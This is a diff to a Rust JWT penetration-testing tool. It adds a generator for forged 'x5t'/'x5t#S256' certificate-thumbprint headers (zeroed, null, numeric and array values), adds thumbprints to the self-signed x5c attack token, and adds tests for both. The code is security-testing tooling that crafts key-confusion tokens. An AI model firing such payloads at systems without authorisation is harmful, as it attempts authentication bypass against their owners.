@@ -15,6 +15,7 @@ pub(crate) const PAYLOAD_TARGETS: &[&str] = &[
     "kid_traversal",
     "kid_predictable",
     "x5c",
+    "x5t",
     "x5c_signed",
     "cty",
     "jwk_embed",
@@ -571,6 +572,34 @@ pub fn generate_x5c_payload(token: &str) -> Result<Vec<String>> {
     payloads
 }
 
+/// Generate X.509 certificate-thumbprint (`x5t` / `x5t#S256`) key-selection probes.
+pub fn generate_x5t_payload(token: &str) -> Result<Vec<String>> {
+    let claims_part = extract_claims_part(token)?;
+    let sha1_thumbprint = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 20]);
+    let sha256_thumbprint = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 32]);
+
+    let variants = [
+        json!({ "alg": "RS256", "typ": "JWT", "x5t": sha1_thumbprint }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t#S256": sha256_thumbprint }),
+        json!({
+            "alg": "RS256",
+            "typ": "JWT",
+            "x5t": sha1_thumbprint,
+            "x5t#S256": sha256_thumbprint,
+        }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t": serde_json::Value::Null }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t#S256": 0 }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t": [sha1_thumbprint] }),
+    ];
+
+    let payloads = variants
+        .iter()
+        .map(|header| encode_header_with_claims(header, claims_part))
+        .collect();
+    info!("Generated x5t/x5t#S256 certificate-thumbprint probes");
+    payloads
+}
+
 /// Generate cty header manipulation payloads
 pub fn generate_cty_payload(token: &str) -> Result<Vec<String>> {
     let claims_part = extract_claims_part(token)?;
@@ -638,6 +667,11 @@ pub fn generate_x5c_signed_payload(token: &str) -> Result<String> {
     let cert = builder.build();
     let cert_der = cert.to_der()?;
 
+    let x5t = general_purpose::URL_SAFE_NO_PAD
+        .encode(openssl::hash::hash(MessageDigest::sha1(), &cert_der)?);
+    let x5t_sha256 = general_purpose::URL_SAFE_NO_PAD
+        .encode(openssl::hash::hash(MessageDigest::sha256(), &cert_der)?);
+
     // RFC 7515 §4.1.6: x5c values are standard base64, not URL-safe base64.
     let cert_b64 = base64::engine::general_purpose::STANDARD.encode(&cert_der);
 
@@ -645,6 +679,8 @@ pub fn generate_x5c_signed_payload(token: &str) -> Result<String> {
         "alg": "RS256",
         "typ": "JWT",
         "x5c": [cert_b64],
+        "x5t": x5t,
+        "x5t#S256": x5t_sha256,
     });
 
     let input = build_signing_input(&header, claims_part)?;
@@ -2000,6 +2036,11 @@ pub fn generate_all_payloads(
         payloads.extend(x5c_payloads);
     }
 
+    // X.509 certificate-thumbprint key selection.
+    if should_generate_all || targets.contains("x5t") {
+        payloads.extend(generate_x5t_payload(token)?);
+    }
+
     // cty header manipulation payloads
     if should_generate_all || targets.contains("cty") {
         let cty_payloads = generate_cty_payload(token)?;
@@ -2398,6 +2439,30 @@ mod tests {
         assert!(payloads.iter().all(|p| {
             let header = get_header_from_token(p).unwrap();
             header.as_object().unwrap().contains_key("x5c")
+        }));
+    }
+
+    #[test]
+    fn test_generate_x5t_payload_covers_both_thumbprint_headers() {
+        let headers: Vec<Value> = generate_x5t_payload(DUMMY_TOKEN)
+            .expect("x5t probes")
+            .iter()
+            .filter_map(|payload| get_header_from_token(payload))
+            .collect();
+
+        assert!(headers
+            .iter()
+            .any(|header| header.as_object().unwrap().contains_key("x5t")));
+        assert!(headers
+            .iter()
+            .any(|header| header.as_object().unwrap().contains_key("x5t#S256")));
+        assert!(headers.iter().any(|header| {
+            let object = header.as_object().unwrap();
+            object.contains_key("x5t") && object.contains_key("x5t#S256")
+        }));
+        assert!(headers.iter().any(|header| {
+            header.get("x5t").is_some_and(Value::is_null)
+                || header.get("x5t#S256").is_some_and(Value::is_number)
         }));
     }
 
@@ -3523,6 +3588,7 @@ mod tests {
     #[test]
     fn test_generate_x5c_signed_payload_verifies_against_embedded_cert() {
         use jsonwebtoken::{Algorithm, DecodingKey, Validation};
+        use openssl::hash::MessageDigest;
         let token = generate_x5c_signed_payload(DUMMY_TOKEN).expect("x5c signed ok");
         let header = get_header_from_token(&token).expect("header");
         let x5c = header.get("x5c").unwrap().as_array().unwrap();
@@ -3533,6 +3599,18 @@ mod tests {
             .unwrap();
 
         let cert = openssl::x509::X509::from_der(&cert_der).unwrap();
+        let expected_x5t =
+            URL_SAFE_NO_PAD.encode(openssl::hash::hash(MessageDigest::sha1(), &cert_der).unwrap());
+        let expected_x5t_sha256 = URL_SAFE_NO_PAD
+            .encode(openssl::hash::hash(MessageDigest::sha256(), &cert_der).unwrap());
+        assert_eq!(
+            header.get("x5t").and_then(Value::as_str),
+            Some(expected_x5t.as_str())
+        );
+        assert_eq!(
+            header.get("x5t#S256").and_then(Value::as_str),
+            Some(expected_x5t_sha256.as_str())
+        );
         let pubkey_pem = cert.public_key().unwrap().public_key_to_pem().unwrap();
 
         let key = DecodingKey::from_rsa_pem(&pubkey_pem).unwrap();
